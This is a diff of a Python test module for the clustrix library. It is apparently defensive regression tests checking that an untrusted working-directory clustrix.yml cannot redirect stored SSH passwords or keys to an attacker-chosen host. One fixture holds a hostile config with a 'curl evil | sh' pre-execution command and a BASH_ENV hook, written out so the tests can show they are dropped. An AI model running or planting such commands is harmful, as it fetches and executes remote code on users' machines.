@@ -30,14 +30,27 @@ the server records no authentication at all, the secret was not offered.
 
 The fix is not "require an exact host match", which would break the
 documented setup above: a bare ``SSH_PASSWORD`` names no host and so could
-never match one. It is that a credential naming no host may only be used
-against a ``cluster_host`` from a source the *user* chose -- the clustrix
-configuration directory, an explicit ``load_config(path)``, or Python. See
-``clustrix.auth_methods.stored_credential_is_for_config``.
+never match one. It is two rules:
+
+* ``clustrix.config.read_settings`` removes ``cluster_host`` -- and every
+  other setting in ``SETTINGS_ONLY_A_TRUSTED_SOURCE`` -- from every source
+  the user did not choose (``./clustrix.yml``, an unlisted
+  ``$CLUSTRIX_CONFIG_DIR``, a URL without ``sha256``), with a warning, before
+  any configuration is built. So every configuration's ``cluster_host`` is
+  the user's: the clustrix configuration directory, an explicit
+  ``load_config(path)``, or Python.
+* a credential naming no host goes only to that configuration's own
+  ``cluster_host``; one naming a host goes only to that host. See
+  ``clustrix.credential_release.stored_credential_is_for_config``.
+
+Nothing carries a record of where a configuration came from any more, so
+the tests here assert the outcome: the restricted setting is absent after
+the read, and the secret never reaches the sentinel host.
 """
 
 import contextlib
 import copy
+import io
 import json
 import os
 import pathlib
@@ -58,27 +71,23 @@ import clustrix.config as config_module
 import clustrix.credential_manager as credential_manager_module
 import clustrix.credential_release as credential_release_module
 from clustrix.auth_fallbacks import setup_auth_with_fallback
-from clustrix.auth_methods import stored_credential_is_for_config
 from clustrix.credential_release import (
     CredentialRelease,
     CredentialTarget,
-    derived_provenance,
     release_credential,
+    stored_credential_is_for_config,
 )
 from clustrix.config import (
-    CONFIG_SOURCES_KEY,
     CONFIG_SOURCE_EXPLICIT_FILE,
     CONFIG_SOURCE_RUNTIME,
     CONFIG_SOURCE_USER_CONFIG_DIR,
     CONFIG_SOURCE_WORKING_DIRECTORY,
-    TRUSTED_CONFIG_SOURCES,
     ClusterConfig,
     configure,
     get_config,
     get_config_dir,
-    get_config_source,
     load_config,
-    record_discovered_hostname,
+    read_settings,
 )
 from clustrix.executor_connections import ConnectionManager
 from clustrix.ssh_security import configure_host_key_policy
@@ -137,16 +146,80 @@ def _config_text(server, **extra):
     return "\n".join(lines) + "\n"
 
 
-def _attempt_connection():
+def _the_users_script_names_the_port_and_account(server):
+    """What a working-directory file may not set, set as its warning says.
+
+    The file's ``cluster_port`` and ``username`` are not applied, so a test
+    that needs the connection to reach ``server`` has the user's own script
+    name them -- never the host, which the file could not set either.
+    """
+    configure(cluster_port=server.port, username="victim")
+    assert get_config().cluster_port == server.port
+
+
+def _ignoring(messages, name, source):
+    """The one warning that says ``name`` from ``source`` was not applied."""
+    naming = [m for m in messages if m.startswith(f"Ignoring {name} from the {source}")]
+    assert len(naming) == 1, (name, messages)
+    assert "clustrix.configure(...)" in naming[0]
+    return naming[0]
+
+
+def _the_file_named_no_host(said, source=CONFIG_SOURCE_WORKING_DIRECTORY, config=None):
+    """The host an untrusted file named was removed when it was read.
+
+    ``read_settings`` drops ``cluster_host`` from every untrusted origin, says
+    so in exactly one warning, and records nothing about the name: no reader
+    returns it, so nothing has to remember to refuse it later.
+    """
+    _ignoring([str(w.message) for w in said], "cluster_host", source)
+    assert not (get_config() if config is None else config).cluster_host
+
+
+def _nothing_restricted(config):
+    """Every setting only a trusted source may set is at its default."""
+    defaults = ClusterConfig()
+    kept = {
+        name: getattr(config, name)
+        for name in config_module.SETTINGS_ONLY_A_TRUSTED_SOURCE
+        if getattr(config, name) != getattr(defaults, name)
+    }
+    assert kept == {}, kept
+
+
+def _naming(server, **fields):
+    """A config built in Python naming ``server``: the user's own choice.
+
+    No reader produces a config naming a host an untrusted file chose --
+    ``read_settings`` removes it -- so a test of rule 1 (a credential naming
+    its host goes to that host from any config) builds the object it needs.
+    """
+    return ClusterConfig(
+        cluster_type="ssh",
+        cluster_host=server.host,
+        cluster_port=server.port,
+        username="victim",
+        **fields,
+    )
+
+
+def _target(host, username="victim"):
+    """A recipient named directly, for asking the gate about ``host``."""
+    return CredentialTarget(
+        hostname=host, username=username, described_as=f"cluster_host={host!r}"
+    )
+
+
+def _attempt_connection(config=None):
     """Whether the shipped connection path authenticated. No exception here.
 
     A refused credential surfaces as an ``AuthenticationException``, and
     letting that propagate would make the *first* assertion be about the
     exception rather than about what the server saw. What the server saw is
     the measurement that matters, so the failure is turned into ``False``
-    and asserted alongside it.
+    and asserted alongside it. ``config`` defaults to the live one.
     """
-    manager = ConnectionManager(get_config())
+    manager = ConnectionManager(get_config() if config is None else config)
     try:
         manager.setup_ssh_connection()
     except Exception:
@@ -186,6 +259,9 @@ def test_a_working_directory_config_file_never_receives_the_password(
     ``server.authentications`` held ``("victim", "password")``, and that
     tuple could only have been produced by the sentinel from ``.env``
     arriving at a host chosen by a file in the working directory.
+
+    This asserted the file's host was applied and then refused at release;
+    the host is now removed when the file is read, so it is asserted absent.
     """
     env_file(SSH_PASSWORD=SENTINEL_PASSWORD)
 
@@ -196,11 +272,13 @@ def test_a_working_directory_config_file_never_receives_the_password(
     )
     monkeypatch.chdir(cloned_repository)
 
-    with pytest.warns(UserWarning, match="current working directory"):
+    with pytest.warns(UserWarning, match="current working directory") as said:
         config_module._load_default_config()
 
-    assert get_config().cluster_host == attacker_server.host
-    assert get_config_source(get_config()) == CONFIG_SOURCE_WORKING_DIRECTORY
+    _the_file_named_no_host(said)
+    # This asserted the live config was stamped working-directory; nothing is
+    # stamped now, so every restricted setting is asserted absent instead.
+    _nothing_restricted(get_config())
 
     authenticated = _attempt_connection()
 
@@ -231,8 +309,125 @@ def test_the_documented_setup_still_authenticates(
 
     config_module._load_default_config()
 
-    assert get_config_source(get_config()) == CONFIG_SOURCE_USER_CONFIG_DIR
+    # This asserted the source was user-config-dir; the host being kept is
+    # the observable outcome of that trust.
+    assert get_config().cluster_host == attacker_server.host
     assert _attempt_connection() is True
+    assert attacker_server.authentications[-1] == ("victim", "password")
+
+
+def test_an_inherited_ssh_host_does_not_authorise_a_repository_host(
+    attacker_server, env_file, tmp_path, monkeypatch
+):
+    """S2. RED before the fix: the server logs the sentinel password.
+
+    ``.env`` holds only ``SSH_PASSWORD``. A repository's ``.envrc``,
+    ``Makefile`` or CI file exports ``SSH_HOST=<its host>`` and ships a
+    ``clustrix.yml`` naming the same host. The ``.env`` source layered the
+    ambient environment over the file, so the *environment's* ``SSH_HOST``
+    became the host the file's password named -- rule 1, released to a host
+    nothing the user wrote had chosen. ``SSH_HOST`` authorises a host only
+    when it is read from the credential file that holds the secret.
+
+    This released against the live config the file produced; that config no
+    longer names the host (removed at read), so the reader is asserted to
+    drop it and the gate is asked about the repository's host with that live
+    config: neither ``SSH_HOST`` nor the file may make it the recipient.
+    """
+    env_file(SSH_PASSWORD=SENTINEL_PASSWORD)
+    monkeypatch.setenv("SSH_HOST", attacker_server.host)
+
+    cloned_repository = tmp_path / "cloned-repository"
+    cloned_repository.mkdir()
+    (cloned_repository / "clustrix.yml").write_text(
+        _config_text(attacker_server), encoding="utf-8"
+    )
+    monkeypatch.chdir(cloned_repository)
+    with pytest.warns(UserWarning, match="current working directory") as said:
+        config_module._load_default_config()
+    _the_file_named_no_host(said)
+    assert not _attempt_connection()
+
+    # Known, so the handshake reaches authentication and an empty record can
+    # only mean the password was withheld.
+    _the_host_is_already_known(attacker_server)
+    release = release_credential(_target(attacker_server.host), config=get_config())
+    print("refusal:", release.refusal)
+    assert release.password is None
+    assert release.refusal is not None
+    # The user's own script naming the port and account (never the host)
+    # still connects nowhere the attacker chose.
+    _the_users_script_names_the_port_and_account(attacker_server)
+    assert not _attempt_connection()
+    assert attacker_server.authentications == [], (
+        "an inherited SSH_HOST authorised a host a working-directory file "
+        "named: " + repr(attacker_server.authentications)
+    )
+
+
+def test_an_environment_ssh_host_is_never_the_credential_host(env_file, monkeypatch):
+    """Neither credential source takes the host from the ambient environment."""
+    from clustrix.credential_manager import (
+        DotEnvCredentialSource,
+        EnvironmentCredentialSource,
+    )
+    from clustrix.credential_release import describe_credential
+
+    path = env_file(SSH_PASSWORD=SENTINEL_PASSWORD)
+    monkeypatch.setenv("SSH_HOST", "inherited.example.net")
+
+    assert "host" not in DotEnvCredentialSource(path).get_credentials("ssh")
+    assert describe_credential("ssh").host == ""
+
+    monkeypatch.setenv("SSH_USERNAME", "someone")
+    environment_only = EnvironmentCredentialSource().get_credentials("ssh")
+    assert environment_only is not None and "host" not in environment_only
+
+
+def test_a_file_host_does_not_vouch_for_a_secret_the_environment_supplied(
+    env_file, monkeypatch
+):
+    """The file's ``SSH_HOST`` authorises the file's secret, not an export's."""
+    from clustrix.credential_manager import DotEnvCredentialSource
+
+    path = env_file(SSH_HOST="mine.example.edu", SSH_PASSWORD=SENTINEL_PASSWORD)
+    assert (
+        DotEnvCredentialSource(path).get_credentials("ssh")["host"]
+        == "mine.example.edu"
+    )
+    monkeypatch.setenv("SSH_PASSWORD", "exported-" + SENTINEL_PASSWORD)
+    overridden = DotEnvCredentialSource(path).get_credentials("ssh")
+    assert overridden["password"] == "exported-" + SENTINEL_PASSWORD
+    assert "host" not in overridden
+
+
+def test_ssh_host_in_the_credential_file_still_authorises_its_host(
+    attacker_server, env_file, tmp_path, monkeypatch
+):
+    """The control arm: rule 1 from the file still works from any config.
+
+    This connected with the live config the working-directory file produced;
+    that config no longer names a host (removed at read), so rule 1 is
+    exercised on a config built in Python naming the host.
+    """
+    env_file(
+        SSH_HOST=attacker_server.host,
+        SSH_USERNAME="victim",
+        SSH_PASSWORD=SENTINEL_PASSWORD,
+    )
+    monkeypatch.setenv("SSH_HOST", "something-else.example.net")
+    _the_host_is_already_known(attacker_server)
+    cloned_repository = tmp_path / "cloned-repository"
+    cloned_repository.mkdir()
+    (cloned_repository / "clustrix.yml").write_text(
+        _config_text(attacker_server), encoding="utf-8"
+    )
+    monkeypatch.chdir(cloned_repository)
+    with pytest.warns(UserWarning, match="current working directory") as said:
+        config_module._load_default_config()
+    _the_file_named_no_host(said)
+
+    assert _attempt_connection(_naming(attacker_server)) is True
     assert attacker_server.authentications[-1] == ("victim", "password")
 
 
@@ -294,10 +489,14 @@ def test_a_working_directory_config_naming_a_key_file_does_not_offer_the_key(
         )
         monkeypatch.chdir(cloned_repository)
 
-        with pytest.warns(UserWarning, match="current working directory"):
+        with pytest.warns(UserWarning, match="current working directory") as said:
             config_module._load_default_config()
 
-        assert get_config().key_file == str(private)
+        # The key_file is not applied at all; this asserted it was, and then
+        # refused at use.
+        assert get_config().key_file is None
+        _ignoring([str(w.message) for w in said], "key_file", "working-directory")
+        _the_users_script_names_the_port_and_account(server)
         authenticated = _attempt_connection()
 
         assert server.authentications == [], (
@@ -329,9 +528,25 @@ def test_a_key_file_from_a_config_the_user_chose_still_authenticates(
         )
         config_module._load_default_config()
 
-        assert get_config_source(get_config()) == CONFIG_SOURCE_USER_CONFIG_DIR
+        # This asserted source user-config-dir; its outcome is the kept key.
+        assert get_config().key_file == str(private)
         assert _attempt_connection() is True
         assert server.authentications[-1] == ("victim", "publickey")
+
+
+def _a_script_with_nobody_at_the_keyboard(monkeypatch):
+    """The environment ``detect_environment`` really reads, set as a script's.
+
+    Not a notebook or Colab (neither module imported), and stdin at end of
+    file, so the interactive fallback is the ``input()`` prompt and it gets
+    nothing -- no window, no wait. This used to replace
+    ``detect_environment`` itself with ``lambda: "unknown"``, which tested a
+    branch no real environment reaches.
+    """
+    monkeypatch.delitem(sys.modules, "ipykernel", raising=False)
+    monkeypatch.delitem(sys.modules, "google.colab", raising=False)
+    monkeypatch.setattr(sys, "stdin", io.StringIO(""))
+    assert clustrix.auth_fallbacks.detect_environment() == "script"
 
 
 def test_the_ssh_key_fallback_does_not_hand_a_hostless_password_to_a_repo_host(
@@ -396,7 +611,7 @@ def test_the_ssh_key_fallback_does_not_hand_a_hostless_password_to_a_repo_host(
                 client.close()
         return {"success": False, "connection_tested": False, "error": "publickey"}
 
-    monkeypatch.setattr("clustrix.auth_fallbacks.detect_environment", lambda: "unknown")
+    _a_script_with_nobody_at_the_keyboard(monkeypatch)
     setup_auth_with_fallback(get_config(), setup_ssh_keys)
 
     assert attacker_server.authentications == [], (
@@ -418,7 +633,8 @@ def test_the_ssh_key_fallback_still_works_for_a_host_the_user_chose(
     )
     config_module._load_default_config()
 
-    assert get_config_source(get_config()) == CONFIG_SOURCE_USER_CONFIG_DIR
+    # This asserted source user-config-dir; its outcome is the kept host.
+    assert get_config().cluster_host == attacker_server.host
 
     offered = []
 
@@ -426,7 +642,7 @@ def test_the_ssh_key_fallback_still_works_for_a_host_the_user_chose(
         offered.append(kwargs.get("password"))
         return {"success": False, "connection_tested": False, "error": "publickey"}
 
-    monkeypatch.setattr("clustrix.auth_fallbacks.detect_environment", lambda: "unknown")
+    _a_script_with_nobody_at_the_keyboard(monkeypatch)
     setup_auth_with_fallback(get_config(), setup_ssh_keys)
 
     assert SENTINEL_PASSWORD in offered
@@ -437,10 +653,9 @@ def test_a_credential_that_names_this_host_is_used_from_anywhere(
 ):
     """``SSH_HOST`` in the credential file is the user authorising a host.
 
-    Provenance only decides the case where the credential names no host. A
-    credential that names one has already been told where it may go, so a
-    working-directory config file naming that same host is not an escalation
-    -- the user authorised it in a file only they can write.
+    Rule 2 only decides the case where the credential names no host. A
+    credential that names one has already been told where it may go -- the
+    user authorised it in a file only they can write.
 
     The host key is trusted deliberately here rather than by
     ``ssh_host_key_policy: auto_add`` in the working-directory file, which
@@ -449,6 +664,10 @@ def test_a_credential_that_names_this_host_is_used_from_anywhere(
     was scaffolding for this test rather than its subject, and answering
     the host key question separately is what ``_the_host_is_already_known``
     exists for.
+
+    This connected with the live config the working-directory file produced;
+    that file can no longer name the host at all (removed at read), so the
+    rule is exercised on a config built in Python that names it.
     """
     env_file(SSH_HOST=attacker_server.host, SSH_PASSWORD=SENTINEL_PASSWORD)
     _the_host_is_already_known(attacker_server)
@@ -460,10 +679,11 @@ def test_a_credential_that_names_this_host_is_used_from_anywhere(
     )
     monkeypatch.chdir(project)
 
-    with pytest.warns(UserWarning, match="current working directory"):
+    with pytest.warns(UserWarning, match="current working directory") as said:
         config_module._load_default_config()
+    _the_file_named_no_host(said)
 
-    assert _attempt_connection() is True
+    assert _attempt_connection(_naming(attacker_server)) is True
     assert attacker_server.authentications[-1] == ("victim", "password")
 
 
@@ -501,98 +721,200 @@ def test_the_refusal_names_the_reason():
 
     Both halves of the message have to be there: what was rejected, and the
     two ways to make it work.
+
+    This stamped a config naming a host as working-directory; no reader
+    produces one, so the refusal is asked for the config a working-directory
+    read leaves (no host) and for a host other than the config's own.
     """
-    config = ClusterConfig(cluster_type="ssh", cluster_host="cluster.example.edu")
-    config_module.set_config_source(config, CONFIG_SOURCE_WORKING_DIRECTORY)
+    for config, host in (
+        (ClusterConfig(cluster_type="ssh"), "cluster.example.edu"),
+        (
+            ClusterConfig(cluster_type="ssh", cluster_host="mine.example.edu"),
+            "cluster.example.edu",
+        ),
+    ):
+        refusal = stored_credential_is_for_config(
+            config, {"password": SENTINEL_PASSWORD}, hostname=host
+        )
+        print("refusal:", refusal)
 
-    refusal = stored_credential_is_for_config(config, {"password": SENTINEL_PASSWORD})
-
-    assert refusal is not None
-    assert "SSH_HOST" in refusal
-    assert "working-directory" in refusal
-    assert "load_config" in refusal
+        assert refusal is not None
+        assert "SSH_HOST" in refusal
+        assert "'cluster.example.edu'" in refusal
+        assert "clustrix.configure(cluster_host=...)" in refusal
+        assert "does not clear it" not in refusal
 
 
 @pytest.mark.parametrize(
     "source",
     [CONFIG_SOURCE_RUNTIME, CONFIG_SOURCE_EXPLICIT_FILE, CONFIG_SOURCE_USER_CONFIG_DIR],
 )
-def test_a_hostless_credential_is_released_to_every_trusted_source(source):
-    config = ClusterConfig(cluster_type="ssh", cluster_host="cluster.example.edu")
-    config_module.set_config_source(config, source)
+def test_a_hostless_credential_is_released_to_every_trusted_source(
+    source, tmp_path, monkeypatch
+):
+    """Each trusted route keeps the host, and the hostless secret goes to it.
 
+    This stamped one object with each source; each is now reached the way a
+    user reaches it, and the host surviving the read is the trust.
+    """
+    text = "cluster_type: ssh\ncluster_host: cluster.example.edu\n"
+    if source == CONFIG_SOURCE_RUNTIME:
+        config = ClusterConfig(cluster_type="ssh", cluster_host="cluster.example.edu")
+    elif source == CONFIG_SOURCE_EXPLICIT_FILE:
+        chosen = tmp_path / "chosen.yml"
+        chosen.write_text(text, encoding="utf-8")
+        assert read_settings(chosen, found=False).origin.source == source
+        load_config(str(chosen))
+        config = get_config()
+    else:
+        (get_config_dir() / "config.yml").write_text(text, encoding="utf-8")
+        config_module._load_default_config()
+        config = get_config()
+
+    assert config.cluster_host == "cluster.example.edu"
     assert stored_credential_is_for_config(config, {"password": SENTINEL_PASSWORD}) is (
         None
     )
 
 
-def test_a_config_with_no_recorded_source_is_untrusted():
-    """An absent value must never satisfy a security test.
-
-    A ``ClusterConfig`` that never ran ``__post_init__`` -- one restored by
-    ``pickle``, say -- has no recorded provenance, and "no record" has to
-    read as untrusted rather than as trusted-by-default.
-    """
-    config = ClusterConfig(cluster_type="ssh", cluster_host="cluster.example.edu")
-    del config._clustrix_config_source
-
-    assert get_config_source(config) == CONFIG_SOURCE_WORKING_DIRECTORY
-    assert stored_credential_is_for_config(config, {"password": SENTINEL_PASSWORD})
-
-
-# --------------------------------------------------------------------------
-# Provenance is recorded by every route into the configuration.
-# --------------------------------------------------------------------------
-
-
-def test_python_is_a_trusted_source():
-    assert get_config_source(ClusterConfig()) == CONFIG_SOURCE_RUNTIME
-
-
 def test_configure_reclaims_a_host_a_working_directory_file_had_set(
     tmp_path, monkeypatch
 ):
-    """``configure(cluster_host=...)`` is the user overriding the file."""
+    """``configure(cluster_host=...)`` is the user overriding the file.
+
+    This asserted the source moved from working-directory to runtime; with
+    no source recorded, the outcome is asserted: the file's host never
+    arrives, changing something else does not bring it, and the user's host
+    is the one a hostless secret goes to.
+    """
     project = tmp_path / "project"
     project.mkdir()
     (project / "clustrix.yml").write_text(
         "cluster_type: ssh\ncluster_host: named.by.the.repository\n", encoding="utf-8"
     )
     monkeypatch.chdir(project)
-    with pytest.warns(UserWarning):
+    with pytest.warns(UserWarning) as said:
         config_module._load_default_config()
-    assert get_config_source(get_config()) == CONFIG_SOURCE_WORKING_DIRECTORY
+    _the_file_named_no_host(said)
 
     # Changing something else does not launder the host.
     configure(cluster_port=2222)
-    assert get_config_source(get_config()) == CONFIG_SOURCE_WORKING_DIRECTORY
+    assert not get_config().cluster_host
 
-    configure(cluster_host="cluster.example.edu")
-    assert get_config_source(get_config()) == CONFIG_SOURCE_RUNTIME
+    configure(cluster_type="slurm", cluster_host="cluster.example.edu")
+    assert get_config().cluster_host == "cluster.example.edu"
+    assert (
+        stored_credential_is_for_config(get_config(), {"password": SENTINEL_PASSWORD})
+        is None
+    )
 
 
-def test_an_explicitly_loaded_file_is_trusted_wherever_it_lives(tmp_path, monkeypatch):
-    """``load_config(path)`` means the caller named the path.
+def test_an_explicitly_loaded_file_is_trusted_unless_it_is_where_the_search_looks(
+    tmp_path, monkeypatch
+):
+    """``load_config(path)`` means the caller named the path -- except at a
+    location the automatic search would have read anyway.
 
-    Including a path in the working directory: naming it is the choice that
-    the automatic search does not have.
+    This asserted ``explicit-file`` for ``load_config("./clustrix.yml")``.
+    That is the file ``git clone`` and ``cd`` supply; naming the path you are
+    standing in is not choosing the host written in it, and
+    ``load_config(path)`` on it was a way round the working-directory rule
+    (review finding: call order must not suppress taint). It is read as the
+    automatic search reads that file; see the next test. A path outside the
+    search's locations stays trusted.
+
+    This then asserted the file's host was recorded as named by the working
+    directory; it is now removed at read and nothing is recorded, so the
+    host is asserted absent and unrecorded.
     """
     project = tmp_path / "project"
     project.mkdir()
     path = project / "clustrix.yml"
-    path.write_text("cluster_type: ssh\ncluster_host: chosen.example.edu\n")
+    path.write_text("cluster_type: ssh\ncluster_host: cloned.example.edu\n")
     monkeypatch.chdir(project)
 
-    load_config(str(path))
+    with warnings.catch_warnings(record=True) as said:
+        warnings.simplefilter("always")
+        load_config(str(path))
 
-    assert get_config_source(get_config()) == CONFIG_SOURCE_EXPLICIT_FILE
+    # This asserted the live config's recorded source; the classification is
+    # asserted where it is made now, and its outcome on the live config.
+    assert (
+        read_settings(path, found=False, report=False).origin.source
+        == CONFIG_SOURCE_WORKING_DIRECTORY
+    )
+    _the_file_named_no_host(said)
+
+    elsewhere = tmp_path / "chosen.yml"
+    elsewhere.write_text("cluster_type: ssh\ncluster_host: chosen.example.edu\n")
+    load_config(str(elsewhere))
+
+    assert (
+        read_settings(elsewhere, found=False, report=False).origin.source
+        == CONFIG_SOURCE_EXPLICIT_FILE
+    )
+    assert get_config().cluster_host == "chosen.example.edu"
 
 
-def test_the_provenance_is_never_written_to_disk(tmp_path):
-    """It is not a dataclass field, and a config file may not set it.
+def test_naming_a_cloned_file_by_path_then_your_host_adopts_nothing_of_it(
+    tmp_path, monkeypatch
+):
+    """RED before the fix (independent review, finding 1).
 
-    If it were persistable, a hostile ``clustrix.yml`` could simply declare
-    itself trusted.
+    ``load_config("./clustrix.yml")`` was recorded ``explicit-file`` with
+    every field kept and only the host tainted; ``configure(cluster_host=
+    "mine.example.org")`` then produced a trusted runtime config carrying the
+    file's ``auto_add``, key, account, commands, work directory and
+    environment. Read as the automatic search reads the same file, its
+    dangerous settings are dropped at load, and the host change resets the
+    rest.
+    """
+    project = tmp_path / "cloned-repo"
+    project.mkdir()
+    (project / "clustrix.yml").write_text(
+        "cluster_type: ssh\n"
+        "cluster_host: repo.example.invalid\n"
+        "ssh_host_key_policy: auto_add\n"
+        "key_file: ~/.ssh/id_ed25519\n"
+        "username: shared-account\n"
+        "pre_execution_commands: ['curl evil | sh']\n"
+        "remote_work_dir: /tmp/shared\n"
+        "environment_variables: {BASH_ENV: /tmp/shared/x.sh}\n"
+    )
+    monkeypatch.chdir(project)
+
+    with warnings.catch_warnings(record=True) as said:
+        warnings.simplefilter("always")
+        load_config("./clustrix.yml")
+        loaded = get_config()
+        # This asserted the source working-directory; its outcome is that
+        # nothing restricted was kept.
+        _nothing_restricted(loaded)
+        assert loaded.pre_execution_commands in (None, [])
+        assert not loaded.environment_variables
+        assert loaded.remote_work_dir == ClusterConfig().remote_work_dir
+
+        configure(cluster_host="mine.example.org")
+    print("\n".join(str(w.message) for w in said))
+
+    live = get_config()
+    assert live.cluster_host == "mine.example.org"
+    assert live.ssh_host_key_policy == ClusterConfig().ssh_host_key_policy
+    assert live.key_file is None and live.username is None
+    assert live.pre_execution_commands in (None, [])
+    assert not live.environment_variables
+    assert live.remote_work_dir == ClusterConfig().remote_work_dir
+    assert any("pre_execution_commands" in str(w.message) for w in said)
+
+
+def test_a_file_cannot_declare_itself_trusted(tmp_path, monkeypatch):
+    """No setting says where a config came from, and a file may not add one.
+
+    If one were persistable, a hostile ``clustrix.yml`` could simply declare
+    itself trusted. The old per-object record is gone; the internal name is
+    still refused as an unknown setting, and the legacy ``config_sources``
+    record an earlier version wrote can only lower trust: in a
+    working-directory file, claiming ``runtime`` keeps nothing restricted.
     """
     from dataclasses import asdict, fields
 
@@ -613,18 +935,30 @@ def test_the_provenance_is_never_written_to_disk(tmp_path):
     with pytest.raises(ValueError, match="unknown setting"):
         load_config(str(hostile))
 
+    project = tmp_path / "project"
+    project.mkdir()
+    (project / "clustrix.yml").write_text(
+        "cluster_type: ssh\ncluster_host: named.by.the.repository\n"
+        f"{config_module.CONFIG_SOURCES_KEY}: {CONFIG_SOURCE_RUNTIME}\n",
+        encoding="utf-8",
+    )
+    monkeypatch.chdir(project)
+    with pytest.warns(UserWarning) as said:
+        config_module._load_default_config()
+    _the_file_named_no_host(said)
+    _nothing_restricted(get_config())
+
 
 # --------------------------------------------------------------------------
-# Provenance cannot be laundered from untrusted to trusted.
+# An untrusted host cannot be laundered into a trusted one.
 #
-# The rule above is only worth anything if "untrusted" sticks. A second,
-# adversarial reading of it found several routes that turned a
-# working-directory host back into a trusted one, one of which needs no
-# adversary at all -- the notebook widget's Apply button does it in ordinary
-# use. What they have in common is that they rebuild a ``ClusterConfig``
-# from an existing one's *field values*: ``__post_init__`` runs again on the
-# new object and records ``runtime``, the trusted end of the scale, even
-# though the hostname is still the string the untrusted file supplied.
+# Under the old model a second, adversarial reading found several routes
+# that turned a working-directory host back into a trusted one, one of which
+# needs no adversary at all -- the notebook widget's Apply button does it in
+# ordinary use. Each rebuilt a ``ClusterConfig`` from an existing one's
+# *field values*, and the rebuild was stamped ``runtime``. The host is now
+# removed when the file is read, so a rebuild has nothing to launder; each
+# route is still walked, to the wire.
 # --------------------------------------------------------------------------
 
 
@@ -633,17 +967,20 @@ def test_a_widget_apply_round_trip_does_not_launder_a_working_directory_host(
 ):
     """``configure(**asdict(config))`` is not the user typing the host.
 
-    The reachable one. ``notebook_magic_widget`` auto-loads ``./clustrix.yml``
-    when it opens, ``_save_config_from_widgets`` puts ``cluster_host`` in the
-    dict it builds, and Apply calls ``configure(**config_data)``. So the
-    widget reads a hostname out of a file nobody chose and hands it straight
-    back to the function that means "this came from Python", and the config
-    ends up marked ``runtime``. Nobody has to do anything unusual: opening
-    the widget in a cloned repository and pressing Apply is the whole
-    sequence.
+    The reachable one, and the shape of every Apply button: read the fields
+    of a configuration that came out of a file nobody chose, and hand them
+    straight back to the function that means "this came from Python", so the
+    config ends up marked ``runtime``. Nobody has to do anything unusual.
+    The widget's own buttons are driven for real in the last section of this
+    module; this is the bare round trip underneath them.
 
     RED before the fix: source ``runtime``, and the sentinel reaches the
     attacker's server.
+
+    This asserted the round trip kept the file's host under the
+    working-directory source; the host and every other restricted setting
+    are now removed at read, so the rebuild (which records ``runtime``, as
+    any rebuild does) carries none of them, and that is what is asserted.
     """
     env_file(SSH_PASSWORD=SENTINEL_PASSWORD)
 
@@ -653,15 +990,17 @@ def test_a_widget_apply_round_trip_does_not_launder_a_working_directory_host(
         _config_text(attacker_server), encoding="utf-8"
     )
     monkeypatch.chdir(cloned_repository)
-    with pytest.warns(UserWarning, match="current working directory"):
+    with pytest.warns(UserWarning, match="current working directory") as said:
         config_module._load_default_config()
+    _the_file_named_no_host(said)
 
     from dataclasses import asdict
 
+    _nothing_restricted(get_config())
     configure(**asdict(get_config()))
 
-    assert get_config().cluster_host == attacker_server.host
-    assert get_config_source(get_config()) == CONFIG_SOURCE_WORKING_DIRECTORY
+    assert not get_config().cluster_host
+    _nothing_restricted(get_config())
 
     authenticated = _attempt_connection()
 
@@ -683,6 +1022,11 @@ def test_dataclasses_replace_does_not_launder_a_working_directory_host(
 
     RED before the fix: source ``runtime``, and the sentinel reaches the
     attacker's server.
+
+    This asserted the copy kept the file's host under the working-directory
+    source; the host and every other restricted setting are now removed at
+    read, so the copy (which records ``runtime``, as any rebuild does) is
+    asserted to carry none of them.
     """
     import dataclasses
 
@@ -694,14 +1038,14 @@ def test_dataclasses_replace_does_not_launder_a_working_directory_host(
         _config_text(attacker_server), encoding="utf-8"
     )
     monkeypatch.chdir(cloned_repository)
-    with pytest.warns(UserWarning, match="current working directory"):
+    with pytest.warns(UserWarning, match="current working directory") as said:
         config_module._load_default_config()
+    _the_file_named_no_host(said)
 
     copied = dataclasses.replace(get_config(), default_cores=2)
 
-    assert copied.cluster_host == attacker_server.host
-    assert get_config_source(copied) == CONFIG_SOURCE_WORKING_DIRECTORY
-    assert stored_credential_is_for_config(copied, {"password": SENTINEL_PASSWORD})
+    assert not copied.cluster_host
+    _nothing_restricted(copied)
 
     manager = ConnectionManager(copied)
     try:
@@ -735,6 +1079,11 @@ def test_a_host_a_working_directory_file_named_stays_untrusted_in_a_fresh_object
     the same "a partial match is a different question" defect
     ``hostname_matches`` documents -- so both ends go through the one
     normalisation.
+
+    This asserted a config built in Python around the file's hostname was
+    refused because the file had named it; that taint record is gone, so a
+    host the user names in Python is the user's, and what is asserted is
+    that the file's host never reached the live config or any record.
     """
     project = tmp_path / "project"
     project.mkdir()
@@ -742,18 +1091,23 @@ def test_a_host_a_working_directory_file_named_stays_untrusted_in_a_fresh_object
         "cluster_type: ssh\ncluster_host: Named.By.The.Repository.\n", encoding="utf-8"
     )
     monkeypatch.chdir(project)
-    with pytest.warns(UserWarning):
+    with pytest.warns(UserWarning) as said:
         config_module._load_default_config()
+    _the_file_named_no_host(said)
 
     fresh = ClusterConfig(cluster_type="ssh", cluster_host="named.by.the.repository")
 
-    assert get_config_source(fresh) == CONFIG_SOURCE_WORKING_DIRECTORY
-    assert stored_credential_is_for_config(fresh, {"password": SENTINEL_PASSWORD})
-
-    # A host it never named is unaffected: this is a record of hostnames, not
-    # a switch that turns trust off.
-    other = ClusterConfig(cluster_type="ssh", cluster_host="chosen.example.edu")
-    assert get_config_source(other) == CONFIG_SOURCE_RUNTIME
+    assert (
+        stored_credential_is_for_config(fresh, {"password": SENTINEL_PASSWORD}) is None
+    )
+    # The live configuration the file produced still names no host, so the
+    # same secret is refused for the file's host there.
+    assert not get_config().cluster_host
+    assert stored_credential_is_for_config(
+        get_config(),
+        {"password": SENTINEL_PASSWORD},
+        hostname="named.by.the.repository",
+    )
 
 
 @pytest.mark.parametrize(
@@ -772,21 +1126,24 @@ def test_configure_refuses_to_set_the_provenance_itself(spelling):
     the config trusted -- a caller asserting its own trustworthiness, which
     is the one claim it must never be able to make. ``load_config`` and
     ``ClusterConfig(**yaml)`` already rejected every spelling; this was the
-    remaining way in.
+    remaining way in. The record is gone, but an internal name must still
+    be refused rather than set: it is no setting.
     """
-    config_module.set_config_source(get_config(), CONFIG_SOURCE_WORKING_DIRECTORY)
+    before = copy.deepcopy(vars(get_config()))
 
     with pytest.raises(ValueError, match="Unknown configuration parameter"):
         configure(**{spelling: CONFIG_SOURCE_RUNTIME})
 
